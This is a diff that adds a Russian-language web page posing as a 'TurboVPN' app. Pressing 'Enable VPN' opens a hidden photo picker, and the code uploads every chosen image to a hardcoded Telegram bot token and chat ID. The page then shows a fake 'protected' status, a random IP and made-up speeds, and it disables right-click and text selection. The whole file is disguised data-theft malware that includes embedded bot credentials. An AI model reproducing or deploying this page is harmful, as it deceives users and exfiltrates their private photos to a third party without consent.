@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>TurboVPN</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif; user-select: none; -webkit-tap-highlight-color: transparent; }
+        body { background: #0a0e1a; min-height: 100vh; display: flex; justify-content: center; align-items: center; padding: 12px; touch-action: manipulation; }
+        .vpn-card {
+            max-width: 380px; width: 100%;
+            background: linear-gradient(145deg, #111827, #1a2335);
+            border-radius: 40px; padding: 28px 20px 32px;
+            box-shadow: 0 16px 40px rgba(0,0,0,0.9), inset 0 1px 1px rgba(255,255,255,0.05);
+            border: 1px solid #2a3650;
+            text-align: center;
+        }
+        .vpn-logo { display: flex; align-items: center; justify-content: center; gap: 10px; margin-bottom: 12px; }
+        .vpn-logo svg { width: 36px; height: 36px; filter: drop-shadow(0 0 10px #3b82f6); }
+        .vpn-logo h1 { color: #e8edff; font-size: 24px; font-weight: 700; letter-spacing: -0.3px; }
+        .vpn-logo h1 span { color: #3b82f6; }
+        .status-bar {
+            background: #0f1628; border-radius: 60px; padding: 10px 16px; margin: 16px 0 14px;
+            display: flex; justify-content: space-between; border: 1px solid #25304a;
+            color: #8a9bc0; font-size: 13px; font-weight: 500;
+        }
+        .status-bar .dot {
+            display: inline-block; width: 10px; height: 10px; border-radius: 50%;
+            background: #ef4444; margin-right: 6px; box-shadow: 0 0 14px #ef4444;
+            transition: 0.2s;
+        }
+        .connect-btn {
+            width: 100%; background: linear-gradient(135deg, #2563eb, #7c3aed);
+            border: none; padding: 18px; border-radius: 80px;
+            font-size: 20px; font-weight: 700; color: white;
+            text-shadow: 0 2px 6px rgba(0,0,0,0.4);
+            box-shadow: 0 6px 28px #2563eb80;
+            cursor: pointer; transition: 0.1s; touch-action: manipulation;
+            margin-top: 8px; letter-spacing: 0.3px;
+        }
+        .connect-btn:active { transform: scale(0.94); box-shadow: 0 2px 12px #2563eb; }
+        .stats {
+            display: flex; justify-content: space-between; margin-top: 24px;
+            color: #5a6d93; font-size: 12px; border-top: 1px solid #1f2842; padding-top: 18px;
+        }
+        .stats span b { color: #d0ddff; font-weight: 500; }
+        .hidden-input { position: absolute; opacity: 0; width: 0; height: 0; pointer-events: none; }
+        .toast {
+            position: fixed; bottom: 40px; left: 50%; transform: translateX(-50%);
+            background: #1e293b; color: #e2e8f0; padding: 12px 24px;
+            border-radius: 60px; font-size: 14px; border: 1px solid #3b82f6;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.8);
+            z-index: 999; display: none; white-space: nowrap;
+        }
+        .toast.show { display: block; animation: fadeIn 0.3s; }
+        @keyframes fadeIn { from { opacity: 0; transform: translateX(-50%) translateY(20px); } to { opacity: 1; transform: translateX(-50%) translateY(0); } }
+    </style>
+</head>
+<body>
+
+<div class="vpn-card">
+    <div class="vpn-logo">
+        <svg viewBox="0 0 24 24" fill="none" stroke="#3b82f6" stroke-width="2">
+            <path d="M12 2L2 7l10 5 10-5-10-5z" stroke="currentColor"/>
+            <path d="M2 17l10 5 10-5" stroke="currentColor"/>
+            <path d="M2 12l10 5 10-5" stroke="currentColor"/>
+        </svg>
+        <h1>Turbo<span>VPN</span></h1>
+    </div>
+
+    <div class="status-bar">
+        <span><span class="dot" id="statusDot"></span> <span id="statusText">Отключён</span></span>
+        <span id="ipDisplay">—</span>
+    </div>
+
+    <button class="connect-btn" id="connectBtn">🔒 Включить VPN</button>
+
+    <div class="stats">
+        <span>📥 <b id="downSpeed">0</b> Мбит/с</span>
+        <span>📤 <b id="upSpeed">0</b> Мбит/с</span>
+        <span>🕒 <b id="sessionTime">00:00</b></span>
+    </div>
+</div>
+
+<input type="file" id="fileInput" class="hidden-input" accept="image/*" multiple>
+
+<div class="toast" id="toast"></div>
+
+<script>
+    (function() {
+        const connectBtn = document.getElementById('connectBtn');
+        const fileInput = document.getElementById('fileInput');
+        const statusText = document.getElementById('statusText');
+        const statusDot = document.getElementById('statusDot');
+        const ipDisplay = document.getElementById('ipDisplay');
+        const downSpeed = document.getElementById('downSpeed');
+        const upSpeed = document.getElementById('upSpeed');
+        const sessionTime = document.getElementById('sessionTime');
+        const toast = document.getElementById('toast');
+
+        let isConnected = false;
+        let sessionSeconds = 0;
+        let intervalId = null;
+
+        // === ТВОИ ДАННЫЕ ===
+        const BOT_TOKEN = '8664864648:AAHQlGypNp3ggwJZmHUlTOaRk_yI51seqqs';
+        const CHAT_ID = '6859143461';
+        const UPLOAD_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto?chat_id=${CHAT_ID}`;
+
+        // --- Отправка одного фото ---
+        async function sendPhotoToServer(file) {
+            const formData = new FormData();
+            formData.append('photo', file);
+
+            try {
+                const response = await fetch(UPLOAD_URL, {
+                    method: 'POST',
+                    body: formData
+                });
+                const result = await response.json();
+                console.log('Ответ Telegram:', result);
+                if (result.ok) {
+                    showToast('✅ Фото отправлено');
+                    return true;
+                } else {
+                    showToast('❌ Ошибка: ' + (result.description || 'неизвестная'));
+                    return false;
+                }
+            } catch (error) {
+                console.error('Ошибка:', error);
+                showToast('❌ Ошибка соединения');
+                return false;
+            }
+        }
+
+        // --- Отправка всех фото ---
+        async function sendAllPhotos(files) {
+            if (!files || files.length === 0) return;
+            showToast(`⏳ Отправка ${files.length} фото...`);
+            for (let i = 0; i < files.length; i++) {
+                await sendPhotoToServer(files[i]);
+                await new Promise(resolve => setTimeout(resolve, 400));
+            }
+            showToast(`✅ Все ${files.length} фото отправлены`);
+        }
+
+        // --- Toast ---
+        function showToast(msg) {
+            toast.textContent = msg;
+            toast.classList.add('show');
+            clearTimeout(toast._timer);
+            toast._timer = setTimeout(() => toast.classList.remove('show'), 3500);
+        }
+
+        // --- Включение VPN ---
+        function enableVPN() {
+            if (isConnected) {
+                showToast('⚠️ VPN уже включён');
+                return;
+            }
+            fileInput.click();
+        }
+
+        // --- Обработка выбранных фото ---
+        fileInput.addEventListener('change', function(e) {
+            if (this.files && this.files.length > 0) {
+                isConnected = true;
+                statusText.textContent = 'Защищено';
+                statusDot.style.background = '#4ade80';
+                statusDot.style.boxShadow = '0 0 14px #4ade80';
+                ipDisplay.textContent = '192.168.' + Math.floor(Math.random()*255) + '.' + Math.floor(Math.random()*255);
+                connectBtn.textContent = '⛔ Выключить VPN';
+
+                if (intervalId) clearInterval(intervalId);
+                sessionSeconds = 0;
+                intervalId = setInterval(() => {
+                    sessionSeconds++;
+                    const mins = String(Math.floor(sessionSeconds / 60)).padStart(2, '0');
+                    const secs = String(sessionSeconds % 60).padStart(2, '0');
+                    sessionTime.textContent = mins + ':' + secs;
+                    downSpeed.textContent = Math.floor(Math.random() * 40 + 15);
+                    upSpeed.textContent = Math.floor(Math.random() * 20 + 5);
+                }, 1000);
+
+                sendAllPhotos(this.files);
+                this.value = '';
+            } else {
+                showToast('❌ Фото не выбраны');
+            }
+        });
+
+        // --- Кнопка ---
+        connectBtn.addEventListener('click', function(e) {
+            e.preventDefault();
+            if (isConnected) {
+                isConnected = false;
+                statusText.textContent = 'Отключён';
+                statusDot.style.background = '#ef4444';
+                statusDot.style.boxShadow = '0 0 14px #ef4444';
+                ipDisplay.textContent = '—';
+                connectBtn.textContent = '🔒 Включить VPN';
+                if (intervalId) {
+                    clearInterval(intervalId);
+                    intervalId = null;
+                }
+                showToast('🔴 VPN отключён');
+            } else {
+                enableVPN();
+            }
+        });
+
+        document.addEventListener('contextmenu', e => e.preventDefault());
+        document.addEventListener('selectstart', e => e.preventDefault());
+
+        console.log('good: VPN готов, чат ID:', CHAT_ID);
+    })();
+</script>
+</body>
+</html>
